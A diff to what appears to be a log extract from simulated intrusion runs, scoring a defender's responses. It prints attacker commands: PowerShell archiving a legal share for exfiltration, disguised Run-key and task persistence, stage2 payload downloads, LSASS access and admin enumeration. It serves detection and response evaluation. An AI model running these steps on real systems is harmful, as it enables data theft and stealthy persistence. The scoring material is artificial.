@@ -1,4 +1,4 @@
-# Attacker steps extracted from 16 recorded runs: record _id, log time, host, step. Long commands are cut off.
+# Attacker steps extracted from 19 recorded runs: record _id, log time, host, step. Long commands are cut off.
 
 ## A1 (1307 log records that day)
    481789 11-12T00:00:00 WKS00 START OUTLOOK.EXE -> C:\Windows\System32\odbcconf.exe | odbcconf.exe /a {REGSVR C:\ProgramData\Microsoft\Windows\WER\Temp\svcexec69.rsp} | CORP\jsmith
@@ -358,3 +358,32 @@
    sweep 31
    logged-on accounts on WKS15 after the run: svc_printadmin
    scorecard: 3 passwords exposed, penalty 8; resets of CORP\svossen and CORP\mkumar2 judged effective at step 2
+
+## L4 (258 log records that day)
+   481985 11-12T00:00:00 WKS07 START EXCEL.EXE -> powershell.exe | powershell -NoLogo -NoProfile -Command "Compress-Archive -Path 'C:\\Users\\Legal\\*' -DestinationPath '\\ops-stage04\sync$\\legal.zip'" | CORP\jsmith pid 14066
+   481987 11-12T00:00:00 WKS07 NET svchost.exe 212.193.160.44 NT AUTHORITY\SYSTEM
+   481988 11-12T00:00:00 WKS07 RUNKEY s\CurrentVersion\Run\\Microsoft\PeriodicSyncSecOps = C:\ProgramData\Microsoft\EdgeUpdate\MicrosoftEdgeUpdateCore.exe CORP\jsmith
+   481991 11-12T03:19:50 zeek-sensor HTTP WKS07 cdn.jsdelivr.net/update/stage2.bin Mozilla/4.0 (compatible; MSIE 7.0)
+   481993 11-12T03:19:50 WKS07 RUNKEY s\CurrentVersion\Run\\Microsoft\PeriodicSyncSecOps = C:\ProgramData\Microsoft\EdgeUpdate\MicrosoftEdgeUpdateCore.exe CORP\jsmith
+   481994 11-12T03:19:50 WKS07 TASK \Microsoft\PeriodicSyncSecOps C:\Program Files\Cisco\Secure Client\vpnagent.exe CORP\jsmith
+   482007 11-12T04:08:44 WKS07 LSASS svchost.exe
+   482089 11-12T04:55:26 WKS07 START MicrosoftEdgeUpdateCore.exe -> powershell.exe | powershell -NoProfile -Command "foreach ($c in $targets) { Get-LocalGroupMember -Group 'Administrators' -ComputerName $c }" | CORP\jsmith pid 15047
+   sweep 31
+   logged-on accounts on WKS07 after the run: bwilson2, rlopez
+   scorecard: 2 passwords exposed, penalty 4; our actions: step 0 kill_process WKS07; step 0 remove_persistence WKS07; step 1 remove_persistence WKS07; step 1 isolate WKS07; step 2 kill_process WKS07; step 2 kill_process WKS07
+
+## L5 (156 log records that day)
+   482594 11-12T00:00:00 WKS21 START EXCEL.EXE -> powershell.exe | powershell -NoLogo -NoProfile -Command "Get-ADGroupMember 'Domain Admins' | ForEach-Object { Get-ADUser $_ -Properties LastLogonHost }" | CORP\jsmith pid 12207
+   482596 11-12T00:00:00 WKS21 NET svchost.exe 176.113.52.19 NT AUTHORITY\SYSTEM
+   482597 11-12T00:00:00 WKS21 RUNKEY CurrentVersion\Run\\Microsoft\ContinuousUpdateITSM = C:\ProgramData\Microsoft\EdgeUpdate\MicrosoftEdgeUpdate.exe CORP\jsmith
+   482600 11-12T02:38:30 zeek-sensor HTTP WKS21 graph.microsoft.com/update/stage2.bin Mozilla/4.0 (compatible; MSIE 7.0)
+   sweep 0
+   logged-on accounts on WKS21 after the run: rlopez2, mkumar
+   scorecard: 0 passwords exposed, penalty 0; our actions: step 0 kill_process WKS21; step 0 remove_persistence WKS21
+
+## L6 (140 log records that day)
+   482054 11-12T00:00:00 SRV-WEB WEB 169.147.12.91 /tools/report/gen 200 Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/
+   482057 11-12T00:00:00 SRV-WEB START w3wp.exe -> powershell.exe | powershell -NoLogo -NoProfile -Command "Start-Process -FilePath 'C:\ProgramData\Microsoft\EdgeUpdate\MicrosoftEdgeUpdate.exe'" | CORP\svc_web pid 23473
+   sweep 0
+   logged-on accounts on SRV-WEB after the run: svc_appadmin, Administrator, svc_printadmin
+   scorecard: 0 passwords exposed, penalty 0; our actions: step 0 kill_process SRV-WEB; step 0 isolate SRV-WEB
